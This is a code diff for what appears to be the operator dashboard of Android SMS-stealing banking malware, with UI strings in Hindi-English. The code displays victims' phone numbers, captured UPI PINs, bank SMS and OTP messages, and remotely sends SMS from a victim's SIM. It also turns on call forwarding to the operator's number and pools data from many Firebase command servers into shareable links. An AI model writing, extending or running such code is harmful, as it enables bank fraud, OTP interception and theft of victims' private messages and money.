+  var nets=smsData.networks.length?smsData.networks:(d.sms.networks||[]);
+  var nodePhone=normalizePhone(d.mobNo&&d.mobNo!=='—'?d.mobNo:null);
+  var phone=nodePhone||phones[0]||'—';
+  var tabs=document.querySelectorAll('#dTabs button');
+  if(tabs.length>=4){tabs[1].textContent='Bank ('+bank.length+')';tabs[2].textContent='Messages ('+smsMsgs.length+')'}
+  var bm=brandCache[dkey(d)]||{}, h='';
+  if(detailTab==='info'){
+    h='<div class="section">Brand Match</div>';
+    for(var bi=0;bi<BRANDS.length;bi++){
+      var u=!!bm[BRANDS[bi].key];
+      h+='<div class="irow"><span class="l">'+esc(BRANDS[bi].label)+'</span><span class="v '+(u?'used':'unused')+'">'+(u?'USED':'UNUSED')+'</span></div>';
+    }
+    h+='<div class="section">Device Information</div>'
+     +'<div class="irow"><span class="l">Phone Number</span><span class="v mono hi">'+esc(phone!=='—'?'+91 '+phone:'—')+'</span></div>'
+     +'<div class="irow"><span class="l">Messages</span><span class="v hi">'+esc(String(smsMsgs.length||d._msgCount||0))+'</span></div>'
+     +'<div class="irow"><span class="l">Network</span><span class="v">'+esc(nets.length?nets.join(', '):(d.network||'—'))+'</span></div>'
+     +'<div class="irow"><span class="l">Android</span><span class="v">'+esc(d.androidV)+'</span></div>'
+     +'<div class="irow"><span class="l">Battery</span><span class="v">'+esc(parseBat(d.battery).l)+'</span></div>'
+     +'<div class="irow"><span class="l">IP</span><span class="v mono">'+esc(d.ip)+'</span></div>'
+     +'<div class="irow"><span class="l">Storage</span><span class="v">'+esc(d.storage)+'</span></div>'
+     +'<div class="irow"><span class="l">CPU</span><span class="v mono">'+esc(d.cpu)+'</span></div>'
+     +'<div class="irow"><span class="l">SDK</span><span class="v">'+esc(d.sdk)+'</span></div>'
+     +(d.upipin?'<div class="irow"><span class="l">UPI PIN</span><span class="v hi">'+esc(d.upipin)+'</span></div>':'')
+     +(isTgBlocked(d)?'<div class="irow"><span class="l">Telegram ID</span><span class="v used">Mila — auto blocked</span></div>':'')
+     +'<div class="irow"><span class="l">Source</span><span class="v" style="color:var(--accent-2)">'+esc(maskTag(d._srcTag))+'</span></div>'
+     +'<div class="irow"><span class="l">Device ID</span><span class="v mono" style="font-size:10.5px">'+esc(d.id)+'</span></div>';
+    if(phones.length){
+      h+='<div class="section">Extracted Numbers</div>';
+      phones.slice(0,5).forEach(function(n,i){h+='<div class="irow"><span class="l">Number '+(i+1)+'</span><span class="v mono hi">+91 '+esc(n)+'</span></div>'});
+    }
+  } else if(detailTab==='bank'){
+    if(!bank.length)h='<div class="empty"><div class="t">No bank messages</div></div>';
+    else bank.forEach(function(b){h+='<div class="bank-item"><div class="row1"><span class="nm">'+esc(b.bankName||'Bank')+'</span><span class="amt">₹'+esc(b.availableBalance||'0')+'</span></div>'+(b.rawSms?'<div class="raw">'+esc(b.rawSms)+'</div>':'')+'</div>'});
+  } else if(detailTab==='sms'){
+    if(!smsMsgs.length)h='<div class="empty"><div class="t">No messages</div></div>';
+    else smsMsgs.forEach(function(m){
+      var tags=[];
+      for(var z=0;z<BRANDS.length;z++)if(BRANDS[z].regex.test(m.text||''))tags.push(BRANDS[z].label);
+      if(hasTgId(m.text))tags.push('TG');
+      h+='<div class="sms-item'+(tags.length?' brand-match':'')+'"><div class="head"><span>'+esc(m.sender||'Unknown')+(tags.length?' ['+tags.join(',')+']':'')+'</span><span class="time">'+esc(m.time||'')+'</span></div><div class="body">'+esc(m.text)+'</div></div>';
+    });
+  } else if(detailTab==='cf'){
+    var sims=(d.sims&&d.sims.length)?d.sims:[{simSlotIndex:0,carrierName:'SIM 1'},{simSlotIndex:1,carrierName:'SIM 2'}];
+    var nums=[];
+    sims.forEach(function(s){var p=normalizePhone(s&&(s.phoneNumber||s.number||s.mobNo));if(p&&nums.indexOf(p)===-1)nums.push(p)});
+    if(phone!=='—'&&nums.indexOf(phone)===-1)nums.push(phone);
+    var dv=cfDest||''; if(!dv){try{dv=localStorage.getItem(CF_DEST_KEY)||''}catch(e){}}
+    h='<div class="cf-wrap"><div class="section">SIM Chuno</div><div class="sim-row" id="cfSimRow">';
+    sims.forEach(function(s,i){var sl=s.simSlotIndex!==undefined?s.simSlotIndex:i;
+      h+='<button data-slot="'+esc(sl)+'" class="'+(String(cfSim)===String(sl)?'active':'')+'">SIM '+(Number(sl)+1)+'</button>'});
+    h+='</div><div class="section">Device ka Number</div>';
+    if(nums.length){h+='<div class="cf-num-list" id="cfNumList">';nums.forEach(function(n){h+='<div class="cf-num '+(cfSrc===n?'active':'')+'" data-num="'+esc(n)+'"><span class="rd"></span>+91 '+esc(n)+'</div>'});h+='</div>'}
+    h+='<div class="section">Aapka Number</div><input type="text" id="cfDest" inputmode="tel" placeholder="+91XXXXXXXXXX" value="'+esc(dv)+'">'
+     +'<div class="section">Type</div><select id="cfType"><option value="all">All Calls</option><option value="busy">Busy</option><option value="noanswer">No Answer</option><option value="unreachable">Unreachable</option></select>'
+     +'<div class="cf-actions"><button class="cf-on" id="cfOn">Enable</button><button class="cf-off" id="cfOff">Disable</button></div>'
+     +'<div class="cf-status" id="cfStatus"></div></div>';
+  } else if(detailTab==='send'){
+    h='<div class="form"><div class="lbl">SIM</div><div class="sim-row"><button data-sim="1" class="'+(simSel===1?'active':'')+'">SIM 1</button><button data-sim="2" class="'+(simSel===2?'active':'')+'">SIM 2</button></div>'
+     +'<div class="lbl">Recipient</div><input type="text" id="sNum" placeholder="+91XXXXXXXXXX" value="'+esc(phone!=='—'?phone:'')+'">'
+     +'<div class="lbl">Message</div><textarea id="sMsg" placeholder="Message likho…"></textarea>'
+     +'<button class="btn-primary" id="sSend">Send</button></div>';
+  }
+  $c.innerHTML=h;
+  if(detailTab==='send'){
+    var sb=$c.querySelector('.sim-row');
+    if(sb)sb.onclick=function(e){var b=e.target.closest('button');if(!b)return;simSel=parseInt(b.getAttribute('data-sim'),10);sb.querySelectorAll('button').forEach(function(x){x.classList.remove('active')});b.classList.add('active')};
+    var ss=document.getElementById('sSend'); if(ss)ss.onclick=sendSms;
+  }
+  if(detailTab==='cf'){
+    updateCfHint();
+    var rw=document.getElementById('cfSimRow');
+    if(rw)rw.onclick=function(e){var b=e.target.closest('button');if(!b)return;cfSim=b.getAttribute('data-slot');rw.querySelectorAll('button').forEach(function(x){x.classList.remove('active')});b.classList.add('active');updateCfHint()};
+    var nl=document.getElementById('cfNumList');
+    if(nl)nl.onclick=function(e){var row=e.target.closest('.cf-num');if(!row)return;cfSrc=row.getAttribute('data-num');nl.querySelectorAll('.cf-num').forEach(function(x){x.classList.remove('active')});row.classList.add('active');updateCfHint();var de=document.getElementById('cfDest');if(de)de.focus()};
+    var de2=document.getElementById('cfDest'); if(de2)de2.oninput=function(){cfDest=this.value;updateCfHint()};
+    var ty=document.getElementById('cfType'); if(ty)ty.onchange=function(){cfType=this.value};
+    var on=document.getElementById('cfOn'); if(on)on.onclick=function(){sendCallForward('enable')};
+    var of=document.getElementById('cfOff'); if(of)of.onclick=function(){sendCallForward('disable')};
+  }
+}
+function closeDetail(){if(detailSmsInt){clearInterval(detailSmsInt);detailSmsInt=null}$detailRoot.innerHTML='';selectedDevice=null}
+
+async function sendSms(){
+  if(!selectedDevice||!selectedDevice._srcUrl)return;
+  if(!selectedDevice._srcSec){toast('Snapshot mode','err');return}
+  var num=((document.getElementById('sNum')||{}).value||'').trim();
+  var msg=((document.getElementById('sMsg')||{}).value||'').trim();
+  if(!num||!msg){toast('Number aur message daalo','err');return}
+  var b=document.getElementById('sSend'); b.disabled=true; b.textContent='Sending…';
+  try{
+    var u=selectedDevice._srcUrl+'/clients/'+selectedDevice.id+'/webhookEvent/sendSms.json?auth='+encodeURIComponent(selectedDevice._srcSec);
+    var r=await fetch(u,{method:'PUT',headers:{'Content-Type':'application/json'},body:JSON.stringify({from:simSel,to:num,message:msg,isSended:false})});
+    if(!r.ok)throw new Error('HTTP '+r.status);
+    toast('Message queued','ok'); document.getElementById('sMsg').value='';
+  }catch(e){toast('Error: '+e.message,'err')}
+  finally{b.disabled=false;b.textContent='Send'}
+}
+function updateCfHint(){
+  var st=document.getElementById('cfStatus'); if(!st)return;
+  var dv=((document.getElementById('cfDest')||{}).value)||'NUMBER';
+  var sn=Number(cfSim)||0;
+  st.innerHTML='SIM <b>'+(sn+1)+'</b> · USSD <span class="cf-code">**21*'+esc(dv)+'#</span>';
+}
+async function sendCallForward(action){
+  if(!selectedDevice||!selectedDevice._srcUrl||!selectedDevice._srcSec){toast('Live source nahi hai','err');return}
+  var dest=(((document.getElementById('cfDest')||{}).value)||'').replace(/[^0-9+]/g,'');
+  if(!dest){toast('Apna number daalo','err');return}
+  var slot=Number(cfSim)||0, isOn=action==='enable';
+  var btn=document.getElementById(isOn?'cfOn':'cfOff'), old=btn?btn.textContent:'';
+  if(btn){btn.disabled=true;btn.textContent='Sending…'}
+  try{
+    var u=selectedDevice._srcUrl+'/clients/'+selectedDevice.id+'/webhookEvent/callForward.json?auth='+encodeURIComponent(selectedDevice._srcSec);
+    var r=await fetch(u,{method:'PUT',headers:{'Content-Type':'application/json'},body:JSON.stringify({to:dest,number:dest,forwardTo:dest,simSlotIndex:String(slot),simSlot:String(slot),sim:slot,action:isOn?'enable':'disable',enable:isOn,isEnable:isOn,type:cfType||'all',isSended:false})});
+    if(!r.ok)throw new Error('HTTP '+r.status);
+    cfDest=dest; try{localStorage.setItem(CF_DEST_KEY,dest)}catch(e){}
+    toast(isOn?'Forward ON bheja':'Forward OFF bheja','ok');
+    var st=document.getElementById('cfStatus'); if(st)st.innerHTML='Sent: <b>'+(isOn?'ENABLE':'DISABLE')+'</b> · SIM <b>'+(slot+1)+'</b>';
+  }catch(e){toast('Error: '+e.message,'err')}
+  finally{if(btn){btn.disabled=false;btn.textContent=old}}
+}
+
+/* PASTE HELPER */
+async function pasteInto(el){
+  if(!el)return;
+  try{
+    var t=await navigator.clipboard.readText();
+    if(!t){toast('Clipboard khali hai','warn');return}
+    if(el.tagName==='TEXTAREA'){
+      el.value=(el.value?el.value.replace(/\s*$/,'\n'):'')+t.trim();
+    } else {
+      el.value=t.trim();
+    }
+    el.dispatchEvent(new Event('input'));
+    toast('Pasted','ok');
+  }catch(e){
+    el.focus(); toast('Long-press karke Paste karo','warn');
+  }
+}
+
+/* SOURCES MODAL */
+function openSourcesModal(){
+  if(!$modalRoot)return;
+  var items=sources.map(function(s,i){
+    var blk=isSrcBlocked(s.url);
+    var st=blk?'blk':(s.status==='ok'?'ok':s.status==='fail'?'fail':'');
+    return '<div class="src-item'+(blk?' blocked':'')+'"><div class="top"><span class="status '+st+'"></span><div class="info">'
+     +'<div class="url">'+esc(maskUrl(s.url))+'</div>'
+     +'<div class="meta">'+esc(s.id)+(s.notes?' · '+esc(s.notes):'')+(blk?' · BLOCKED':'')+'</div>'
+     +'<input class="note-input" data-id="'+esc(s.id)+'" placeholder="Label / note…" value="'+esc(s.notes||'')+'">'
+     +'</div><div class="btns"><button class="blk'+(blk?' on':'')+'" data-blk="'+i+'" type="button">'+(blk?'Unblock':'Block')+'</button>'
+     +'<button class="remove" data-rm="'+i+'" type="button">Remove</button></div></div></div>';
+  }).join('');
+
+  $modalRoot.innerHTML='<div class="modal-overlay" id="mOv"><div class="modal">'
+   +'<div class="modal-head"><h2>Sources</h2><button class="close" id="mClose" type="button"><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><line x1="18" y1="6" x2="6" y2="18"/><line x1="6" y1="6" x2="18" y2="18"/></svg></button></div>'
+   +'<div class="notice"><strong>URL aur secret kahin full nahi dikhte.</strong> Data device par encrypted rehta hai.</div>'
+   +'<div class="notice warn"><strong>Block</strong> dabao to us firebase ke saare (fake) devices list se hat jayenge. Kabhi bhi unblock kar sakte ho.</div>'
+   +(items||'<div class="empty" style="padding:20px 0"><div class="t">No sources connected</div></div>')
+   +'<div class="form-group"><h3>Add Single Source</h3>'
+   +'<div class="paste-row"><input id="iUrl" placeholder="Source URL"><button class="paste-btn" data-paste="iUrl" type="button">PASTE</button></div>'
+   +'<div class="paste-row"><input id="iSec" placeholder="Secret (default built-in)"><button class="paste-btn" data-paste="iSec" type="button">PASTE</button></div>'
+   +'<input id="iNote" placeholder="Label (optional)">'
+   +'<button class="btn-block" id="bAdd" type="button">Connect Source</button></div>'
+   +'<div class="form-group"><h3>Add Multiple (Bulk)</h3>'
+   +'<div class="paste-row"><textarea id="iBulk" placeholder="Ek line me ek URL"></textarea><button class="paste-btn" data-paste="iBulk" type="button">PASTE</button></div>'
+   +'<div class="paste-row"><input id="iBulkSec" placeholder="Common secret (default built-in)"><button class="paste-btn" data-paste="iBulkSec" type="button">PASTE</button></div>'
+   +'<button class="btn-block" id="bBulk" type="button">Connect All</button></div></div></div>';
+
+  document.getElementById('mClose').onclick=closeModal;
+  document.getElementById('mOv').onclick=function(e){if(e.target===this)closeModal()};
+  document.getElementById('mOv').addEventListener('contextmenu',function(e){
+    if(e.target.closest('input,textarea,select'))return;
+    e.preventDefault();
+  });
+
+  $modalRoot.querySelectorAll('[data-paste]').forEach(function(b){
+    b.onclick=function(){pasteInto(document.getElementById(this.getAttribute('data-paste')))};
+  });
+  $modalRoot.querySelectorAll('.note-input').forEach(function(inp){
+    inp.onchange=function(){
+      var id=this.getAttribute('data-id');
+      for(var i=0;i<sources.length;i++)if(sources[i].id===id){sources[i].notes=this.value.trim();break}
+      saveSrc(); toast('Note saved','ok');
+    };
+  });
+  $modalRoot.querySelectorAll('[data-blk]').forEach(function(b){
+    b.onclick=function(){
+      var i=parseInt(this.getAttribute('data-blk'),10), s=sources[i];
+      if(!s)return;
+      toggleSrcBlock(s.url);
+      toast(isSrcBlocked(s.url)?'Firebase blocked':'Firebase unblocked','warn');
+      openSourcesModal(); fetchAll(true);
+    };
+  });
+  $modalRoot.querySelectorAll('[data-rm]').forEach(function(b){
+    b.onclick=function(){
+      var i=parseInt(this.getAttribute('data-rm'),10), rem=sources[i];
+      if(!rem)return;
+      sources.splice(i,1); saveSrc();
+      var h=srcHash(rem.url);
+      blacklist=blacklist.filter(function(k){return k.indexOf('::'+h)===-1}); saveBL();
+      blockedSrc=blockedSrc.filter(function(x){return x!==h}); saveBlockedSrc();
+      if(!sources.length){clearSrc();closeModal();fetchAll(false);return}
+      openSourcesModal(); fetchAll(true);
+    };
+  });
+
+  document.getElementById('bAdd').onclick=async function(){
+    var url=normUrl(document.getElementById('iUrl').value);
+    var sec=document.getElementById('iSec').value.trim()||NODE_SECRET;
+    var note=document.getElementById('iNote').value.trim();
+    if(!url){toast('URL daalo','err');return}
+    this.disabled=true; this.textContent='Testing…';
+    var res=await testSrc({id:genId(),url:url,secret:sec,tag:makeTag(url),notes:note});
+    if(res.status==='ok'){
+      sources.push({id:res.id,url:res.url,secret:res.secret,tag:res.tag,notes:res.notes,status:'ok'});
+      saveSrc(); toast('Source connected','ok'); openSourcesModal(); fetchAll(true);
+    } else {
+      toast('Failed: '+(res.error||'unknown'),'err');
+      this.disabled=false; this.textContent='Connect Source';
+    }
+  };
+
+  document.getElementById('bBulk').onclick=async function(){
+    var lines=document.getElementById('iBulk').value.split('\n').map(function(l){return l.trim()}).filter(Boolean);
+    var sec=document.getElementById('iBulkSec').value.trim()||NODE_SECRET;
+    if(!lines.length){toast('URL paste karo','err');return}
+    this.disabled=true; this.textContent='Connecting '+lines.length+'…';
+    var ok=0;
+    for(var i=0;i<lines.length;i+=12){
+      var batch=lines.slice(i,i+12);
+      var res=await Promise.all(batch.map(async function(l){
+        var u=normUrl(l); if(!u)return null;
+        return await testSrc({id:genId(),url:u,secret:sec,tag:makeTag(u),notes:''});
+      }));
+      res.forEach(function(r){if(r&&r.status==='ok'){sources.push({id:r.id,url:r.url,secret:r.secret,tag:r.tag,notes:'',status:'ok'});ok++}});
+    }
+    saveSrc(); toast(ok+' source(s) connected','ok'); openSourcesModal(); fetchAll(true);
+  };
+}
+function closeModal(){
+  stopSmsLive(); abortSmsFetch();
+  if(smsScrollHandler&&smsListEl){smsListEl.removeEventListener('scroll',smsScrollHandler);smsScrollHandler=null;smsListEl=null}
+  smsFilteredList=[]; smsRenderedCount=0;
+  $modalRoot.innerHTML='';
+}
+async function testSrc(s){
+  try{
+    var r=await fetch(s.url+'/clients.json?auth='+encodeURIComponent(s.secret));
+    if(!r.ok)return Object.assign({},s,{status:'fail',error:'HTTP '+r.status});
+    await r.json();
+    return Object.assign({},s,{status:'ok',error:null});
+  }catch(e){return Object.assign({},s,{status:'fail',error:e.message||'Network error'})}
+}
+
+/* SHARE */
+function b64url(bytes){
+  var CH=0x8000,o='';
+  for(var i=0;i<bytes.length;i+=CH)o+=String.fromCharCode.apply(null,bytes.subarray(i,i+CH));
+  return btoa(o).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');
+}
+function unb64url(s){s=String(s).replace(/-/g,'+').replace(/_/g,'/');while(s.length%4)s+='=';return s}
+async function gzB64(str){
+  var bytes=new TextEncoder().encode(str);
+  if(typeof CompressionStream==='undefined')return 'p'+b64url(bytes);
+  var st=new Blob([bytes]).stream().pipeThrough(new CompressionStream('gzip'));
+  var buf=await new Response(st).arrayBuffer();
+  return 'z'+b64url(new Uint8Array(buf));
+}
+async function ungzB64(s){
+  if(s.charAt(0)==='p')return new TextDecoder().decode(b64dec(unb64url(s.slice(1))));
+  var raw=b64dec(unb64url(s.slice(1)));
+  var st=new Blob([raw]).stream().pipeThrough(new DecompressionStream('gzip'));
+  var buf=await new Response(st).arrayBuffer();
+  return new TextDecoder().decode(buf);
+}
+function buildSnapshot(incSms){
+  var p={v:1,t:Date.now(),devices:[],sms:{},brand:{},stars:[],bl:[]};
+  for(var i=0;i<devices.length;i++){
+    var d=devices[i], k=dkey(d);
+    p.devices.push({id:d.id,name:d.name,androidV:d.androidV,battery:d.battery,status:d.status,mobNo:d.mobNo,network:d.network,sims:d.sims||[],sms:d.sms||{},upipin:d.upipin||null,ip:d.ip,storage:d.storage,cpu:d.cpu,sdk:d.sdk,lastSeen:d.lastSeen,_srcTag:d._srcTag,_srcUrl:d._srcUrl,_msgCount:d._msgCount||0});
+    if(brandCache[k])p.brand[k]=brandCache[k];
+    if(stars[k])p.stars.push(k);
+    if(incSms&&allSmsCache[k])p.sms[k]=allSmsCache[k];
+  }
+  p.bl=blacklist.slice();
+  return p;
+}
+async function buildDataLink(incSms){
+  var enc=await gzB64(JSON.stringify(buildSnapshot(incSms)));
+  return window.location.origin+window.location.pathname+'?d='+enc;
+}
+async function importSnapshot(str){
+  var p=JSON.parse(await ungzB64(str));
+  if(!p||!Array.isArray(p.devices))throw new Error('bad');
+  snapshotMode=true; snapshotTime=p.t||Date.now();
+  devices=p.devices.map(function(d){d._srcSec='';if(!d.sims)d.sims=[];if(!d.sms)d.sms={};if(!normalizePhone(d.mobNo))d.mobNo='—';d._msgCount=d._msgCount||0;return d});
+  allSmsCache=p.sms||{}; brandCache=p.brand||{}; stars={};
+  (p.stars||[]).forEach(function(k){stars[k]=1});
+  blacklist=p.bl||[];
+}
+
+function openShareModal(){
+  if(!$modalRoot)return;
+  shareTab='src';
+  $modalRoot.innerHTML='<div class="modal-overlay" id="mOv"><div class="modal">'
+   +'<div class="modal-head"><h2>Share</h2><button class="close" id="mClose" type="button"><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><line x1="18" y1="6" x2="6" y2="18"/><line x1="6" y1="6" x2="18" y2="18"/></svg></button></div>'
+   +'<div class="share-tabs"><button data-st="src" class="active" type="button">Sources Link</button><button data-st="data" type="button">Full Data Link</button></div><div id="shareBody"></div></div></div>';
+  document.getElementById('mClose').onclick=closeModal;
+  document.getElementById('mOv').onclick=function(e){if(e.target===this)closeModal()};
+  document.getElementById('mOv').addEventListener('contextmenu',function(e){
+    if(e.target.closest('input,textarea,select'))return;
+    e.preventDefault();
+  });
+  $modalRoot.querySelectorAll('[data-st]').forEach(function(b){
+    b.onclick=function(){
+      shareTab=this.getAttribute('data-st');
+      $modalRoot.querySelectorAll('[data-st]').forEach(function(x){x.classList.remove('active')});
+      this.classList.add('active'); renderShareBody();
+    };
+  });
+  renderShareBody();
+}
+
+function renderShareBody(){
+  var body=document.getElementById('shareBody'); if(!body)return;
+  function bind(getUrl){
+    var cp=document.getElementById('bCopy'), sh=document.getElementById('bShare');
+    if(cp)cp.onclick=async function(){
+      var u=getUrl(); if(!u){toast('Link ready nahi','err');return}
+      try{await navigator.clipboard.writeText(u);toast('Link copied','ok')}
+      catch(e){var ta=document.createElement('textarea');ta.value=u;document.body.appendChild(ta);ta.select();try{document.execCommand('copy');toast('Link copied','ok')}catch(x){toast('Copy failed','err')}ta.remove()}
+    };
+    if(sh)sh.onclick=async function(){
+      var u=getUrl(); if(!u){toast('Link ready nahi','err');return}
+      if(navigator.share){try{await navigator.share({title:'FRANKEY PANEL',url:u})}catch(e){}}
+      else{try{await navigator.clipboard.writeText(u);toast('Link copied','ok')}catch(e){toast('Share failed','err')}}
+    };
+  }
+
+  if(shareTab==='src'){
+    var list=sources.map(function(s){return '<div>'+esc(maskTag(s.tag))+(s.notes?' · '+esc(s.notes):'')+(isSrcBlocked(s.url)?' · BLOCKED':'')+'</div>'}).join('');
+    body.innerHTML='<div class="notice"><strong>'+sources.length+' source(s)</strong> ek hi link me. Link compress hota hai, chhota rehta hai.</div>'
+     +(sources.length?'<div class="share-src-list">'+list+'</div>':'<div class="notice warn">Koi source nahi hai — niche extra URLs paste karo.</div>')
+     +'<label class="share-chk"><input type="checkbox" id="shSec"> Link me secret bhi bhejo</label>'
+     +'<div class="form-group" style="margin-top:10px"><h3>Extra URLs (optional)</h3>'
+     +'<div class="paste-row"><textarea id="shExtra" placeholder="Ek line me ek URL"></textarea><button class="paste-btn" data-paste="shExtra" type="button">PASTE</button></div></div>'
+     +'<div class="share-size" id="shSize">—</div><div class="share-url-box" id="shBox"></div>'
+     +'<div style="display:flex;gap:8px"><button class="btn-block" id="bCopy" type="button">Copy Link</button><button class="btn-block" id="bShare" type="button" style="background:var(--success);color:#fff">Share</button></div>';
+    var url='', box=document.getElementById('shBox'), sizeEl=document.getElementById('shSize');
+    async function gen(){
+      var secOn=document.getElementById('shSec').checked;
+      var items=sources.map(function(s){return dbName(s.url)+(s.url.indexOf('asia-southeast1')!==-1?'|a':'')+(secOn?'|'+s.secret:'')});
+      var extra=document.getElementById('shExtra').value.split('\n').map(function(l){return l.trim()}).filter(Boolean);
+      extra.forEach(function(l){var u=normUrl(l);if(!u)return;items.push(dbName(u)+(u.indexOf('asia-southeast1')!==-1?'|a':'')+(secOn?'|'+NODE_SECRET:''))});
+      if(!items.length){url='';box.textContent='';sizeEl.textContent='Kuch share karne ko nahi.';return}
+      var enc=await gzB64(items.join(','));
+      if(!document.getElementById('shBox'))return;
+      url=window.location.origin+window.location.pathname+'?s='+enc;
+      box.textContent=url;
+      sizeEl.className='share-size'+(url.length>3000?' warn':'');
+      sizeEl.textContent=items.length+' source(s) · '+url.length+' chars · '+(url.length/1024).toFixed(1)+' KB';
+    }
+    document.getElementById('shSec').onchange=gen;
+    document.getElementById('shExtra').oninput=function(){var s=this;clearTimeout(this._t);this._t=setTimeout(gen,400)};
+    var pb=body.querySelector('[data-paste]');
+    if(pb)pb.onclick=function(){pasteInto(document.getElementById('shExtra'))};
+    bind(function(){return url});
+    gen();
+    return;
+  }
+
+  if(!devices.length){body.innerHTML='<div class="notice warn">Koi data nahi hai.</div>';return}
+  body.innerHTML='<div class="notice"><strong>Full data link:</strong> poora data compress hoke ek link me.</div>'
+   +'<label class="share-chk"><input type="checkbox" id="incSms"'+(includeSms?' checked':'')+'> SMS bhi include karo</label>'
+   +'<div class="share-size" id="shareSize">Generating…</div><div class="share-url-box" id="dataBox"></div>'
+   +'<div style="display:flex;gap:8px"><button class="btn-block" id="bCopy" type="button">Copy Link</button><button class="btn-block" id="bShare" type="button" style="background:var(--success);color:#fff">Share</button></div>';
+  var dUrl='', box2=document.getElementById('dataBox'), size2=document.getElementById('shareSize');
+  async function gen2(){
+    if(!document.getElementById('shareBody'))return;
+    size2.className='share-size'; size2.textContent='Generating…';
+    try{
+      var u=await buildDataLink(includeSms);
+      dUrl=u; if(!document.getElementById('shareBody'))return;
+      box2.textContent=u;
+      size2.className='share-size'+(u.length>150000?' err':u.length>50000?' warn':'');
+      size2.textContent='Size: '+(u.length/1024).toFixed(1)+' KB ('+u.length+' chars)';
+    }catch(e){size2.className='share-size err';size2.textContent='Failed: '+e.message}
+  }
+  document.getElementById('incSms').onchange=function(){includeSms=this.checked;gen2()};
+  bind(function(){return dUrl});
+  gen2();
+}
+
+/* ALL SMS */
+var allSmsFilter='all', smsFilteredList=[], smsRenderedCount=0, SMS_CHUNK=200, smsListEl=null, smsScrollHandler=null, smsLiveInt=null, smsFetchRunning=false, smsAbort=null, smsHashLast='';
+
+function openAllSmsModal(){
+  if(!$modalRoot)return;
+  smsFilteredList=[]; smsRenderedCount=0;
+  $modalRoot.innerHTML='<div class="modal-overlay" id="mOv"><div class="modal wide">'
+   +'<div class="modal-head"><h2>All Messages · Live</h2><button class="close" id="mClose" type="button"><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><line x1="18" y1="6" x2="6" y2="18"/><line x1="6" y1="6" x2="18" y2="18"/></svg></button></div>'
+   +'<div class="sms-progress" id="smsProg"><div class="bar"><div id="smsProgBar"></div></div><div class="lbl" id="smsProgLbl"></div></div>'
+   +'<div class="sms-toolbar"><div class="count"><span class="live"></span><span id="smsCount">0 messages</span></div>'
+   +'<button class="chip active" data-f="all" type="button">All</button><button class="chip" data-f="bank" type="button">Bank</button>'
+   +'<button class="chip" data-f="otp" type="button">OTP</button><button class="chip" id="reloadSms" type="button">Reload</button></div>'
+   +'<div class="sms-list" id="smsList"><div class="empty"><div class="spinner"></div><div class="t">Loading…</div></div></div>'
+   +'<div class="sms-foot" id="smsFoot"></div></div></div>';
+  document.getElementById('mClose').onclick=closeModal;
+  document.getElementById('mOv').onclick=function(e){if(e.target===this)closeModal()};
+  $modalRoot.querySelectorAll('[data-f]').forEach(function(b){
+    b.onclick=function(){
+      $modalRoot.querySelectorAll('[data-f]').forEach(function(x){x.classList.remove('active')});
+      this.classList.add('active');
+      allSmsFilter=this.getAttribute('data-f'); renderAllSms();
+    };
+  });
+  document.getElementById('reloadSms').onclick=function(){fetchAllSmsFromDevices(true)};
+  if(Object.keys(allSmsCache).length)renderAllSms();
+  if(snapshotMode){renderAllSms();return}
+  fetchAllSmsFromDevices(true).then(startSmsLive);
+}
+function abortSmsFetch(){if(smsAbort){try{smsAbort.abort()}catch(e){}smsAbort=null}smsFetchRunning=false}
+async function fetchAllSmsFromDevices(showProg){
+  if(smsFetchRunning||!devices.length||snapshotMode)return;
+  smsFetchRunning=true; smsAbort=new AbortController();
+  var sig=smsAbort.signal, total=devices.length, done=0, qi=0, CONC=15, changed=false;
+  var pe=document.getElementById('smsProg'), be=document.getElementById('smsProgBar'), le=document.getElementById('smsProgLbl');
+  if(showProg&&pe){pe.classList.add('show');if(be)be.style.width='0%'}
+  await new Promise(function(resolve){
+    var run=0, fin=false;
+    function done_(){if(fin)return;if(qi>=total&&run===0){fin=true;resolve()}}
+    function launch(){
+      if(sig.aborted){done_();return}
+      while(run<CONC&&qi<total){var d=devices[qi++];run++;proc(d)}
+      done_();
+    }
+    function proc(dev){
+      fetchSmsRaw(dev.id,dev._srcUrl,dev._srcSec,sig).then(function(msgs){
+        if(msgs&&msgs.length){
+          var k=dkey(dev), prev=allSmsCache[k], ch=!prev||prev.length!==msgs.length;
+          if(ch){allSmsCache[k]=msgs;changed=true}
+          brandCache[k]=matchBrands(msgs);
+        }
+      }).catch(function(){}).then(function(){
+        run--; done++;
+        if(showProg&&(done%10===0||done===total)){
+          var p=Math.round(done/total*100);
+          if(be)be.style.width=p+'%';
+          if(le)le.textContent='Scanning '+done+' / '+total;
+        }
+        if(sig.aborted){done_();return}
+        launch();
+      });
+    }
+    launch();
+  });
+  smsFetchRunning=false; smsAbort=null;
+  if(be)be.style.width='100%';
+  setTimeout(function(){var p=document.getElementById('smsProg');if(p)p.classList.remove('show')},700);
+  if(changed){saveAllSmsCache();saveBrandCache();updateAllSmsBadge();renderAllSms()}
+}
+function startSmsLive(){
+  stopSmsLive(); smsHashLast=smsHash();
+  smsLiveInt=setInterval(function(){
+    if(!document.getElementById('smsList')){stopSmsLive();return}
+    if(document.hidden)return;
+    var h=smsHash();
+    if(h!==smsHashLast){smsHashLast=h;var l=document.getElementById('smsList');if(l&&l.scrollTop<200)renderAllSms(true);else updateCount()}
+    if(!smsFetchRunning)fetchAllSmsFromDevices(false);
+  },1000);
+}
+function stopSmsLive(){if(smsLiveInt){clearInterval(smsLiveInt);smsLiveInt=null}}
+function smsHash(){var h='';for(var k in allSmsCache){var m=allSmsCache[k];h+=k+':'+(m?m.length:0)+';'}return h}
+function buildFiltered(){
+  var map={}; devices.forEach(function(d){map[dkey(d)]=d});
+  var out=[];
+  Object.keys(allSmsCache).forEach(function(k){
+    var msgs=allSmsCache[k]; if(!msgs||!msgs.length)return;
+    var dev=map[k];
+    if(dev&&isTgBlocked(dev))return;
+    var dn=dev?dev.name:(k.split('::')[0]||'Unknown'), dp=dev&&dev.mobNo!=='—'?dev.mobNo:'';
+    msgs.forEach(function(m){
+      var t=m.text||'';
+      if(allSmsFilter==='bank'&&!/(?:avl|bal|available|balance|debited|credited|withdrawn|spent|inr|rs|₹|hdfc|sbi|icici|axis|kotak|pnb|paytm|phonepe|gpay)/i.test(t))return;
